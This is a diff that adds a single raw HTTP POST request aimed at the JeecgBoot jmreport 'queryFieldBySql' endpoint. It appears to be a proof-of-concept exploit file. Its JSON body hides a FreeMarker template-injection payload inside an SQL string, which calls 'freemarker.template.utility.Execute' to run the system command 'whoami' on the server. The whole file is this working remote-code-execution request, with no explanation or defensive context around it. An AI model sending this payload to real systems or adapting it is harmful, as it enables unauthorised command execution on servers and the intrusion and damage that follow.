@@ -1,0 +1,9 @@
+POST /jeecg-boot/jmreport/queryFieldBySql HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 100
+Content-Type: application/json
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/116.0
+
+{"sql":"select '<#assign value=\"freemarker.template.utility.Execute\"?new()>${value(\"whoami\")}'"}
